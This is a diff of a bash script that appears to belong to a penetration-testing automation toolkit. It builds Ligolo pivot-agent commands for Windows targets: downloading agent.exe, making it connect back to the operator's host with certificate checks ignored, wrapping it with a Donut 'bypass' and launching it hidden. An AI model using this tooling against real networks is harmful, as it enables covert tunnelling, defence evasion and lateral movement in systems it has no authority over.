@@ -620,7 +620,7 @@ get_ligolo_agent_commands_windows() {
 
 get_ligolo_agent_commands() {
     set_windows_temp_dir
-    local ligolo_proxy_port=$(sudo ss -tnlp | grep "\"proxy\"" | awk '{print $4}' | sed -E 's/.*:([0-9]+)$/\1/')
+    ligolo_proxy_port=$(sudo ss -tnlp | grep "\"proxy\"" | awk '{print $4}' | sed -E 's/.*:([0-9]+)$/\1/')
     echo "Ligolo proxy is running on port $ligolo_proxy_port"
     local command="$temp_dir\\agent.exe --connect $host_ip:$ligolo_proxy_port --ignore-cert"    
     generate_windows_download "agent.exe" "$temp_dir\\agent.exe"
@@ -646,13 +646,18 @@ get_ligolo_proxy_commands() {
 ligolo_agent_bypass() {
     local target_binary="agent.exe"
     local agent_command
-    get_ligolo_agent_commands
+    get_ligolo_agent_commands_windows
     agent_command=$(echo "$agent_command" | sed -E 's/.*\\agent.exe//')
     local target_binary_arguments="$agent_command"
     create_donut_bypass
+    get_command_hidden_instance
 }
 
 perform_pivot() {
+    perform_pivot_ligolo "$1"
+}
+
+perform_pivot_ligolo() {
     if [[ -z "$pivot_agent_os" ]]; then
         pivot_agent_os="linux"
         echo "Pivot agent OS not specified, defaulting to linux."
@@ -663,13 +668,18 @@ perform_pivot() {
     fi
     if [[ "$pivot_agent_os" == *"windows"* ]]; then
         get_ligolo_agent_commands_windows
+        ligolo_agent_bypass
     fi
     get_ligolo_proxy_commands
     if [[ -z $pivot_agent_ip ]]; then
         echo "Pivot agent IP not specified, unable to determine if connected"
-        return 1
+        exit 1
     fi
     echo "pivot_agent_ip: $pivot_agent_ip, ligolo_proxy_port: $ligolo_proxy_port"
+    if [[ -z "$ligolo_proxy_port" ]]; then
+        echo "Ligolo proxy port not found, unable to determine if connected"
+        exit 1
+    fi
     if ss -tpn | grep "$pivot_agent_ip" | grep ":$ligolo_proxy_port"; then
         echo "Pivot agent is connected to Ligolo proxy."
     else
